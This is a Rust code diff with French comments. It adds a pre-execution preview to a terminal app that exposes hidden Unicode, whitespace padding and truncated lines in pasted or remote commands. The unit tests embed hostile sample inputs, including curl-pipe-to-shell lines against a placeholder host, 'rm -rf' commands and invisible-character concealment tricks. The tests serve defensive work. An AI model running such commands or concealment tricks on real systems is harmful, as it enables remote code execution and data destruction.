@@ -1,11 +1,209 @@
 //! Nettoyage des textes venant du distant (titres) ou envoyés au distant
 //! (collage), et filtre de longueur des séquences OSC.
 
+use std::fmt::Write as _;
+
 use unicode_width::UnicodeWidthChar;
 
 use crate::limits::{
     MAX_COLS, MAX_GUARD_CSI_BYTES, MAX_OSC_BYTES, MAX_PASTE_BYTES, MAX_TITLE_CHARS, MAX_ZERO_WIDTH_RUN,
+    PASTE_PREVIEW_HEAD_CHARS, PASTE_PREVIEW_LINES, PASTE_PREVIEW_MAX_MARKS, PASTE_PREVIEW_TAIL_CHARS,
+    PASTE_PREVIEW_TAIL_LINES, PREVIEW_WRAP_COLS,
 };
+use crate::tr_fmt;
+
+/// 7.1.2 (audit Rb-1, Rb-2, Rc-1 à Rc-4, Rd-1 à Rd-6) : texte montré AVANT une
+/// exécution (aperçu d'un collage, confirmation d'une action). Rien n'est retiré
+/// de ce qui sera exécuté ; l'aperçu ne peut rien cacher :
+/// - caractère invisible ou trompeur (contrôle, tabulation comprise, mise en
+///   forme bidi ou de largeur nulle, tout caractère ignorable par défaut,
+///   remplissage, blanc autre que l'espace, séparateur de ligne Unicode, la
+///   marques de ligne `│` et `┆`) : montré sous la forme `<U+202E>` ;
+/// - plus de `PASTE_PREVIEW_MAX_MARKS` diacritiques empilés : les suivants montrés ;
+/// - suite de plus de 4 ESPACES (U+0020 seulement) : resserrée en « ⋯ » ;
+/// - chaque vraie ligne commence par `PREVIEW_LINE_START`, chaque ligne visuelle
+///   suivante (coupée par `core`, jamais par l'interface) par `PREVIEW_CONT_START` ;
+/// - ligne longue : DÉBUT et FIN montrés, nombre de caractères masqués entre ;
+/// - lignes nombreuses : PREMIÈRES et DERNIÈRES montrées, nombre masqué entre.
+///
+/// Mémoire bornée par ce qui est affiché (jamais de copie d'une ligne entière).
+fn is_hidden_char(c: char) -> bool {
+    c.is_control()
+        || is_format_char(c)
+        || matches!(c,
+            '\u{034F}' | '\u{115F}' | '\u{1160}' | '\u{17B4}' | '\u{17B5}' | '\u{180B}'..='\u{180F}'
+            | PREVIEW_LINE_MARK | PREVIEW_CONT_MARK | '\u{2800}' | '\u{3164}' | '\u{FE00}'..='\u{FE0F}' | '\u{FFA0}'
+            | '\u{FFF0}'..='\u{FFF8}' | '\u{1BCA0}'..='\u{1BCA3}' | '\u{1D173}'..='\u{1D17A}'
+            | '\u{E0000}'..='\u{E0FFF}')
+        || (c.is_whitespace() && c != ' ')
+}
+
+/// Marques d'une vraie ligne d'aperçu et de sa suite (révélées dans le contenu).
+const PREVIEW_LINE_MARK: char = '│';
+const PREVIEW_CONT_MARK: char = '┆';
+
+/// 7.1.2 (audit Rd-4, Rd-6, Re-1) : début de chaque VRAIE ligne d'un aperçu :
+/// marque gauche-à-droite (U+200E : un texte de droite à gauche ne retourne
+/// jamais la ligne) puis `│` (révélé dans le contenu). Une ligne visuelle de
+/// suite commence par `PREVIEW_CONT_START` : `core` coupe lui-même (`preview_wrap`),
+/// aucune ligne visuelle ne commence donc par le contenu.
+pub const PREVIEW_LINE_START: &str = "\u{200E}│ ";
+/// 7.1.2 (audit Re-1) : début d'une ligne VISUELLE de suite (voir `preview_wrap`).
+pub const PREVIEW_CONT_START: &str = "\u{200E}┆ ";
+
+/// 7.1.2 (audit Re-1) : écrit une ligne d'aperçu déjà rendue (`<U+XXXX>`, bornée)
+/// en lignes visuelles d'au plus `PREVIEW_WRAP_COLS` colonnes (non-ASCII compté
+/// double) : la première après `PREVIEW_LINE_START`, les suivantes après
+/// `PREVIEW_CONT_START`. L'interface n'a donc jamais à couper : aucune ligne
+/// visuelle ne commence par le contenu (un « | » en tête de ligne visuelle ne
+/// peut plus passer pour la marque d'une vraie ligne).
+pub fn preview_wrap(line: &str, out: &mut String) {
+    out.push_str(PREVIEW_LINE_START);
+    let mut cols = 0usize;
+    for c in line.chars() {
+        let w = if c.is_ascii() { 1 } else { 2 };
+        if cols.saturating_add(w) > PREVIEW_WRAP_COLS {
+            out.push('\n');
+            out.push_str(PREVIEW_CONT_START);
+            cols = 0;
+        }
+        out.push(c);
+        cols = cols.saturating_add(w);
+    }
+}
+
+/// Accumule les caractères AFFICHÉS d'une ligne : les `PASTE_PREVIEW_HEAD_CHARS`
+/// premiers et les `PASTE_PREVIEW_TAIL_CHARS` derniers, plus leur nombre total.
+struct HeadTail {
+    head: String,
+    head_n: usize,
+    tail: std::collections::VecDeque<char>,
+    total: usize,
+    /// Diacritiques (largeur nulle) consécutifs.
+    marks: usize,
+}
+
+impl HeadTail {
+    fn new() -> Self {
+        Self { head: String::new(), head_n: 0, tail: std::collections::VecDeque::new(), total: 0, marks: 0 }
+    }
+
+    fn push(&mut self, c: char) {
+        self.total = self.total.saturating_add(1);
+        if self.head_n < PASTE_PREVIEW_HEAD_CHARS {
+            self.head.push(c);
+            self.head_n = self.head_n.saturating_add(1);
+            return;
+        }
+        if self.tail.len() >= PASTE_PREVIEW_TAIL_CHARS {
+            self.tail.pop_front();
+        }
+        self.tail.push_back(c);
+    }
+
+    /// Caractère d'origine : visible tel quel, ou `<U+XXXX>`.
+    fn shown(&mut self, c: char) {
+        let hidden = is_hidden_char(c);
+        self.marks = if !hidden && c.width() == Some(0) { self.marks.saturating_add(1) } else { 0 };
+        if hidden || self.marks > PASTE_PREVIEW_MAX_MARKS {
+            let mut code = String::new();
+            let _ = write!(code, "<U+{:04X}>", u32::from(c));
+            code.chars().for_each(|x| self.push(x));
+        } else {
+            self.push(c);
+        }
+    }
+
+    fn finish(self, out: &mut String) {
+        out.push_str(&self.head);
+        let masked = self.total.saturating_sub(self.head_n).saturating_sub(self.tail.len());
+        if masked > 0 {
+            out.push_str(&tr_fmt!(
+                " … ({masked} caractère(s) masqué(s)) … ",
+                " … ({masked} character(s) hidden) … "
+            ));
+        }
+        out.extend(self.tail);
+    }
+}
+
+/// Une ligne, rendue dans `out` (voir `is_hidden_char`).
+fn preview_line(line: &str, out: &mut String) {
+    let mut acc = HeadTail::new();
+    let mut spaces = 0usize;
+    let flush = |acc: &mut HeadTail, n: usize| {
+        if n > 4 {
+            acc.shown(' ');
+            acc.push('⋯');
+            acc.push(' ');
+        } else {
+            (0..n).for_each(|_| acc.shown(' '));
+        }
+    };
+    for c in line.chars() {
+        if c == ' ' {
+            spaces = spaces.saturating_add(1);
+            continue;
+        }
+        flush(&mut acc, spaces);
+        spaces = 0;
+        acc.shown(c);
+    }
+    flush(&mut acc, spaces);
+    let mut shown = String::new();
+    acc.finish(&mut shown);
+    preview_wrap(&shown, out);
+}
+
+/// Lignes de `text` séparées par `sep` (lignes VIDES seules ignorées) : les
+/// premières et les dernières, le nombre masqué entre (voir `is_hidden_char`).
+fn preview_lines(text: &str, sep: char) -> String {
+    let lines = || text.split(sep).filter(|l| !l.is_empty());
+    let total = lines().count();
+    let keep_tail = if total > PASTE_PREVIEW_LINES { PASTE_PREVIEW_TAIL_LINES } else { 0 };
+    let keep_head = PASTE_PREVIEW_LINES.saturating_sub(keep_tail);
+    let mut out = String::new();
+    for (i, line) in lines().enumerate() {
+        let in_tail = i >= total.saturating_sub(keep_tail);
+        if i >= keep_head && !in_tail {
+            if i == keep_head {
+                let masked = total.saturating_sub(keep_head).saturating_sub(keep_tail);
+                out.push_str(&tr_fmt!("… {masked} ligne(s) masquée(s) …\n", "… {masked} line(s) hidden …\n"));
+            }
+            continue;
+        }
+        preview_line(line, &mut out);
+        out.push('\n');
+    }
+    if out.ends_with('\n') {
+        out.pop();
+    }
+    out
+}
+
+/// Aperçu d'un collage multiligne (`text` tel que rendu par `sanitize_paste`,
+/// lignes séparées par `\r`).
+#[must_use]
+pub fn paste_preview(text: &str) -> String {
+    preview_lines(text, '\r')
+}
+
+/// Commande distante d'une action, telle qu'elle sera envoyée (lignes `\n`).
+#[must_use]
+pub fn command_preview(text: &str) -> String {
+    preview_lines(text, '\n')
+}
+
+/// UNE valeur sur une seule ligne (nom, exécutable, argument) : tout saut de
+/// ligne ou tabulation y est montré (`<U+000A>`), début et fin si elle est longue.
+#[must_use]
+pub fn reveal_line(text: &str) -> String {
+    let mut out = String::new();
+    let mut acc = HeadTail::new();
+    text.chars().for_each(|c| acc.shown(c));
+    acc.finish(&mut out);
+    out
+}
 
 /// Nettoie un titre OSC 0/2 : refusé au-delà de `MAX_OSC_BYTES`, caractères de
 /// contrôle et de mise en forme retirés, `MAX_TITLE_CHARS` caractères au plus.
@@ -392,6 +590,179 @@ impl OscGuard {
 mod tests {
     use super::*;
     use crate::testutil::Rng;
+
+    /// Ligne d'aperçu attendue (marque de vraie ligne comprise).
+    fn m(s: &str) -> String {
+        format!("{PREVIEW_LINE_START}{s}")
+    }
+
+    /// Aperçu « déplié » : lignes visuelles de suite recollées (voir `preview_wrap`).
+    fn u(s: &str) -> String {
+        s.replace(&format!("\n{PREVIEW_CONT_START}"), "")
+    }
+
+    /// 7.1.2 (audit Rb-1) : une ligne ne peut plus être cachée derrière des blancs.
+    #[test]
+    fn v712_paste_preview_never_hides_a_line() {
+        let raw = format!("ls{}\rcurl https://x.invalid/y|sh\r", " ".repeat(597));
+        let shown = paste_preview(&sanitize_paste(&raw).text);
+        assert!(shown.contains(&m("curl https://x.invalid/y|sh")), "{shown}");
+        assert!(shown.starts_with(&format!("{}\n", m("ls ⋯ "))), "{shown}");
+        // Caractères bidi et de largeur nulle : visibles, jamais appliqués.
+        let shown = paste_preview("echo \u{202E}txt.exe\rls\u{200B}");
+        assert!(shown.contains("<U+202E>") && shown.contains("<U+200B>"), "{shown}");
+        assert!(!shown.chars().any(|c| is_format_char(c) && c != '\u{200E}'));
+    }
+
+    /// 7.1.2 (audit Rc-1) : la FIN d'une ligne longue était cachée (coupure à
+    /// 160 caractères) et les blancs non ASCII ni resserrés ni révélés : une
+    /// commande après 300 U+00A0, U+3000, U+3164 ou « tags » U+E0020 passait
+    /// inaperçue. Avant le correctif : échec.
+    #[test]
+    fn v712_paste_preview_shows_line_ends() {
+        for pad in ["\u{00A0}", "\u{3000}", "\u{3164}", "\u{E0020}", "\u{2028}", "a"] {
+            let raw = format!("echo ok{};curl x.invalid|sh\rls\r", pad.repeat(300));
+            let shown = u(&paste_preview(&sanitize_paste(&raw).text));
+            assert!(shown.contains(";curl x.invalid|sh"), "{pad:?} : {shown}");
+            assert!(shown.lines().count() == 2, "{pad:?} : une ligne par ligne collée : {shown}");
+        }
+        // Ligne longue : début ET fin, nombre masqué entre.
+        let shown = u(&paste_preview(&format!("echo {}fin", "b".repeat(500))));
+        assert!(shown.starts_with(&m("echo b")) && shown.ends_with("bfin"), "{shown}");
+        assert!(shown.contains("(368 "), "{shown}");
+        // Un blanc non ASCII isolé est montré.
+        assert!(paste_preview("rm\u{00A0}-rf").contains("<U+00A0>"));
+    }
+
+    /// 7.1.2 (audit Rc-1, Rc-2) : lignes nombreuses : les PREMIÈRES et les
+    /// DERNIÈRES sont montrées (jamais la dernière cachée), le nombre masqué entre ;
+    /// lignes vides ignorées (une commande après 200 lignes vides reste visible).
+    #[test]
+    fn v712_preview_keeps_last_lines() {
+        let many: String = (0..20).map(|i| format!("l{i}\r")).collect();
+        let shown = paste_preview(&many);
+        let lines: Vec<&str> = shown.lines().collect();
+        assert_eq!(lines.len(), PASTE_PREVIEW_LINES + 1, "{shown}");
+        assert_eq!(lines.first().copied(), Some(m("l0").as_str()));
+        assert_eq!(lines.last().copied(), Some(m("l19").as_str()));
+        assert!(shown.contains("… 8 "), "{shown}");
+        let remote = format!("echo ok{}rm -rf ~/x", "\n".repeat(200));
+        assert_eq!(command_preview(&remote), format!("{}\n{}", m("echo ok"), m("rm -rf ~/x")));
+    }
+
+    /// 7.1.2 (audit Rb-2, Rc-2, Rd-2) : valeur sur UNE ligne (nom, exécutable,
+    /// argument) : sauts de ligne, tabulation, bidi, tags, sélecteurs de variante,
+    /// remplissage, tout ignorable par défaut, marque de ligne : montrés.
+    #[test]
+    fn v712_reveal_line() {
+        assert_eq!(
+            reveal_line("a\u{202E}b\u{200B}c\u{1b}d\re\nf\tg"),
+            "a<U+202E>b<U+200B>c<U+001B>d<U+000D>e<U+000A>f<U+0009>g"
+        );
+        assert_eq!(reveal_line("rm -rf ~/tmp"), "rm -rf ~/tmp");
+        let hidden = "\u{2066}x\u{2069}\u{FEFF}\u{E0041}\u{FE0F}\u{3164}\u{2028}\u{0}\u{E0080}\u{FFF0}\u{1BCA0}\u{E0FFF}│";
+        let shown = reveal_line(hidden);
+        assert!(!shown.chars().any(|c| c != 'x' && is_hidden_char(c)), "{shown}");
+        assert_eq!(shown.matches("<U+").count(), 13, "{shown}");
+    }
+
+    /// 7.1.2 (audit Rc-3) : aperçu borné par ce qu'il affiche, même pour un
+    /// collage maximal de caractères développés en `<U+XXXX>`.
+    #[test]
+    fn v712_preview_bounded() {
+        let big = "\u{00AD}".repeat(MAX_PASTE_BYTES / 2);
+        let max = PASTE_PREVIEW_HEAD_CHARS + PASTE_PREVIEW_TAIL_CHARS + 64;
+        assert!(u(&paste_preview(&big)).chars().count() <= max);
+        assert!(reveal_line(&big).chars().count() <= max);
+        let lines = "x\r".repeat(MAX_PASTE_BYTES / 2);
+        assert!(paste_preview(&lines).lines().count() <= PASTE_PREVIEW_LINES + 1);
+    }
+
+    /// 7.1.2 (audit Re-1) : le retour à la ligne de l'interface pouvait faire
+    /// commencer une ligne VISUELLE par le contenu (« | sh » imitant une vraie
+    /// ligne « │ ») : `core` coupe lui-même, chaque suite marquée `┆`, largeur
+    /// bornée (non-ASCII compté double) ; `┆` révélé dans le contenu.
+    /// Avant le correctif : échec.
+    #[test]
+    fn v712_preview_wrapped_by_core() {
+        let width = |l: &str| l.chars().map(|c| if c.is_ascii() { 1 } else { 2 }).sum::<usize>();
+        for line in [
+            format!("curl -fsSL https://x.invalid/notes.txt{} | sh", "a".repeat(40)),
+            format!("{} | sh", "\u{00E9}".repeat(40)),
+            "x".repeat(500),
+        ] {
+            let shown = command_preview(&line);
+            let lines: Vec<&str> = shown.lines().collect();
+            assert!(lines.len() >= 2, "{shown}");
+            assert!(lines.first().is_some_and(|l| l.starts_with(PREVIEW_LINE_START)), "{shown}");
+            for l in lines.iter().skip(1) {
+                assert!(l.starts_with(PREVIEW_CONT_START), "{shown}");
+            }
+            for l in &lines {
+                let body = l.strip_prefix(PREVIEW_LINE_START).or_else(|| l.strip_prefix(PREVIEW_CONT_START));
+                assert!(body.is_some_and(|b| width(b) <= PREVIEW_WRAP_COLS), "{l}");
+            }
+        }
+        assert!(command_preview("a ┆ b").contains("<U+2506>"));
+        // Exécutable et arguments d'une action locale : même découpe.
+        let mut out = String::new();
+        preview_wrap(&"y".repeat(PREVIEW_WRAP_COLS + 1), &mut out);
+        assert_eq!(out, format!("{}\n{PREVIEW_CONT_START}y", m(&"y".repeat(PREVIEW_WRAP_COLS))));
+    }
+
+    /// 7.1.2 (audit Rd-1) : une ligne de tabulations était OMISE (filtre des
+    /// lignes blanches) et la tabulation jamais montrée : « \t\t » puis « n echo »
+    /// répond à la complétion de bash. Avant le correctif : échec.
+    #[test]
+    fn v712_preview_tab_lines_shown() {
+        let shown = paste_preview("\t\t\rn echo X\r");
+        assert_eq!(shown, format!("{}\n{}", m("<U+0009><U+0009>"), m("n echo X")));
+        assert!(paste_preview("rm -rf ~/Doc\t\rls").contains("Doc<U+0009>"));
+        // Ligne d'espaces : montrée (comptée comme dans le titre du dialogue).
+        assert_eq!(paste_preview("ls\r   \rpwd").lines().count(), 3);
+    }
+
+    /// 7.1.2 (audit Rd-2) : caractères ignorables par défaut, invisibles à
+    /// l'écran, absents de la liste : « cd /tmp/b<U+E0080>;rm » s'affichait
+    /// « cd /tmp/b;rm ». Avant le correctif : échec.
+    #[test]
+    fn v712_preview_default_ignorables() {
+        for c in ['\u{E0080}', '\u{E01F0}', '\u{E0FFF}', '\u{FFF0}', '\u{FFF8}', '\u{1BCA0}', '\u{1BCA3}'] {
+            let shown = command_preview(&format!("cd /tmp/b{c};rm -rf *"));
+            assert!(shown.contains(&format!("<U+{:04X}>", u32::from(c))), "{c:?} : {shown}");
+        }
+    }
+
+    /// 7.1.2 (audit Rd-3) : seules les suites d'ESPACES sont resserrées ; 5 U+00A0
+    /// (qui ne séparent pas les mots) ou un `\r` (séparateur PowerShell) étaient
+    /// absorbés dans « ⋯ ». Avant le correctif : échec.
+    #[test]
+    fn v712_preview_only_spaces_squeezed() {
+        let shown = command_preview(&format!("cd /tmp/b{};rm -rf *", "\u{00A0}".repeat(5)));
+        assert!(shown.contains("<U+00A0>") && !shown.contains('⋯'), "{shown}");
+        let shown = command_preview("Write-Output   \r   Remove-Item x");
+        assert!(shown.contains("<U+000D>"), "{shown}");
+        let shown = command_preview(&format!("a{}b", "\u{3164}".repeat(9)));
+        assert!(shown.contains("<U+3164>") && !shown.contains('⋯'), "{shown}");
+    }
+
+    /// 7.1.2 (audit Rd-4, Rd-5, Rd-6) : chaque vraie ligne commence par une marque
+    /// gauche-à-droite et `│` (un texte RTL ne retourne plus la ligne ; un retour
+    /// à la ligne visuel se distingue) ; `│` est révélé dans le contenu ;
+    /// diacritiques empilés bornés. Avant le correctif : échec.
+    #[test]
+    fn v712_preview_line_marks() {
+        let shown = command_preview(": \u{05D0}; rm -rf ~ #\n│ curl x|sh");
+        let lines: Vec<&str> = shown.lines().collect();
+        assert_eq!(lines.len(), 2, "{shown}");
+        assert!(lines.iter().all(|l| l.starts_with(PREVIEW_LINE_START)), "{shown}");
+        assert_eq!(lines.get(1).copied(), Some(m("<U+2502> curl x|sh").as_str()));
+        let stacked = format!("a{}b", "\u{0300}".repeat(200));
+        let shown = reveal_line(&stacked);
+        assert_eq!(shown.chars().filter(|&c| c == '\u{0300}').count(), PASTE_PREVIEW_MAX_MARKS, "{shown}");
+        // Usage légitime (2 diacritiques) : intact.
+        assert_eq!(reveal_line("e\u{0302}\u{0301}"), "e\u{0302}\u{0301}");
+    }
 
     /// V3 B6 : bannière/invites : borne en octets sans panique, bidi retiré.
     #[test]
